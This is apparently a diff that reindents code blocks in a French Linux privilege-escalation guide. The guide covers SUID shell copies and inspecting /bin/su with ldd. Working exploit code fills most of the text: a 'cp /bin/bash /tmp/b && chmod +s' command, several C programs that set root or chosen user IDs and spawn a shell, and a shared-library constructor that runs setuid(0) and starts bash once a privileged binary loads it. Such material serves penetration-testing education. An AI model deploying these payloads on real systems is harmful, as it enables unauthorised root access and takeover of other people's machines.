@@ -15,9 +15,9 @@ cp /bin/bash /tmp/b && chmod +s /tmp/b
 ```c
 //gcc payload.c -o payload
 int main(void){
-setresuid(0, 0, 0); //Set as user suid user
-system("/bin/sh");
-return 0;
+    setresuid(0, 0, 0); //Set as user suid user
+    system("/bin/sh");
+    return 0;
 }
 ```
 
@@ -28,9 +28,9 @@ return 0;
 #include <sys/types.h>
 
 int main(){
-setuid(getuid());
-system("/bin/bash");
-return 0;
+    setuid(getuid());
+    system("/bin/bash");
+    return 0;
 }
 ```
 
@@ -41,11 +41,11 @@ return 0;
 #include <unistd.h>
 
 int main(void) {
-char *const paramList[10] = {"/bin/bash", "-p", NULL};
-const int id = 1000;
-setresuid(id, id, id);
-execve(paramList[0], paramList, NULL);
-return 0;
+    char *const paramList[10] = {"/bin/bash", "-p", NULL};
+    const int id = 1000;
+    setresuid(id, id, id);
+    execve(paramList[0], paramList, NULL);
+    return 0;
 }
 ```
 ## Écraser un fichier pour escalader les privilèges
@@ -64,14 +64,14 @@ Voici des fichiers et interfaces courants de contrôle des privilèges locaux : 
 Vérifier quelles bibliothèques partagées un binaire utilise ; dans cet exemple, inspecter `/bin/su` avec `ldd`.<sup>[[9]](#references)</sup>
 ```bash
 ldd /bin/su
-linux-vdso.so.1 (0x00007ffef06e9000)
-libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
-libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
-libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
-libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
-libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
-libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
-/lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
+        linux-vdso.so.1 (0x00007ffef06e9000)
+        libpam.so.0 => /lib/x86_64-linux-gnu/libpam.so.0 (0x00007fe473676000)
+        libpam_misc.so.0 => /lib/x86_64-linux-gnu/libpam_misc.so.0 (0x00007fe473472000)
+        libaudit.so.1 => /lib/x86_64-linux-gnu/libaudit.so.1 (0x00007fe473249000)
+        libc.so.6 => /lib/x86_64-linux-gnu/libc.so.6 (0x00007fe472e58000)
+        libdl.so.2 => /lib/x86_64-linux-gnu/libdl.so.2 (0x00007fe472c54000)
+        libcap-ng.so.0 => /lib/x86_64-linux-gnu/libcap-ng.so.0 (0x00007fe472a4f000)
+        /lib64/ld-linux-x86-64.so.2 (0x00007fe473a93000)
 ```
 `ldd` affiche les dépendances des objets partagés, tandis que le linker dynamique utilise les métadonnées ELF et ses règles de recherche pour les charger à l’exécution.<sup>[[9]](#references)[[10]](#references)</sup>
 
@@ -102,9 +102,9 @@ void inject()__attribute__((constructor));
 
 void inject()
 {
-setuid(0);
-setgid(0);
-system("/bin/bash");
+    setuid(0);
+    setgid(0);
+    system("/bin/bash");
 }
 ```
 Si le remplacement est chargé avec succès par un processus privilégié **`/bin/su`**, ce constructeur peut démarrer **`/bin/bash`** avec les privilèges de ce processus ; le résultat exact dépend de l'environnement.<sup>[[10]](#references)[[15]](#references)</sup>
